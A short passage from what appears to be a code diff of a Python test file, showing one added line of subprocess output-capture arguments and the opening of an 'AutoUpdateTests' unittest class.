+                              capture_output=True, text=True, encoding="utf-8", errors="replace")
 
 
 class AutoUpdateTests(unittest.TestCase):
